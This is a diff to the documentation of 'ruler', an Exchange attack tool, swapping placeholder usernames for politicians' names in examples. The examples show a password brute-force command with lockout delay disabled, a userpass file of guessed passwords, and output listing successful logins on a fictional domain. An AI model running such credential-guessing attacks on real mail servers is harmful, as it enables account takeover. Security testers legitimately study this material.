@@ -29,36 +29,36 @@ You should see your brute-force in action:
 ./ruler --domain evilcorp.ninja --insecure brute --users ~/users.txt --passwords ~/passwords.txt --delay 0 --verbose
 
 [*] Starting bruteforce
-[x] Failed: cindy.baker:P@ssw0rd
-[x] Failed: henry.hammond:P@ssw0rd
-[x] Failed: john.ford:P@ssw0rd
-[x] Failed: cindy.baker:August2016
-[x] Failed: henry.hammond:August2016
-[+] Success: john.ford:August2016
+[x] Failed: bob.dole:P@ssw0rd
+[x] Failed: george.bush:P@ssw0rd
+[x] Failed: bill.clinton:P@ssw0rd
+[x] Failed: bob.dole:August2016
+[x] Failed: george.bush:August2016
+[+] Success: bill.clinton:August2016
 [*] Multiple attempts. To prevent lockout - delaying for 0 minutes.
-[x] Failed: cindy.baker:Evilcorp@2016
-[x] Failed: henry.hammond:Evilcorp@2016
-[x] Failed: cindy.baker:3V1lc0rp
-[x] Failed: henry.hammond:3V1lc0rp
+[x] Failed: bob.dole:Evilcorp@2016
+[x] Failed: george.bush:Evilcorp@2016
+[x] Failed: bob.dole:3V1lc0rp
+[x] Failed: george.bush:3V1lc0rp
 [*] Multiple attempts. To prevent lockout - delaying for 0 minutes.
-[x] Failed: henry.hammond:Password1
-[+] Success: cindy.baker:Password1
+[x] Failed: george.bush:Password1
+[+] Success: bob.dole:Password1
 ```
 
 Alternatively, you can specify a userpass file with the ```--userpass``` option. The userpass file should be colon-delimited with one pair of credentials per line:
 
 ```
 $ cat userpass.txt
-john.ford:August2016
-henry.hammond:Password!2016
-cindy.baker:Password1
+bill.clinton:August2016
+george.bush:Password!2016
+bob.dole:Password1
 
 ./ruler --domain evilcorp.ninja --insecure brute --userpass userpass.txt -v
 
 [*] Starting bruteforce
-[+] Success: john.ford:August2016
-[x] Failed: henry.hammond:Password!2016
-[+] Success: cindy.baker:Password1
+[+] Success: bill.clinton:August2016
+[x] Failed: george.bush:Password!2016
+[+] Success: bob.dole:Password1
 ```
 
 There are a few other flags that work with ```brute```
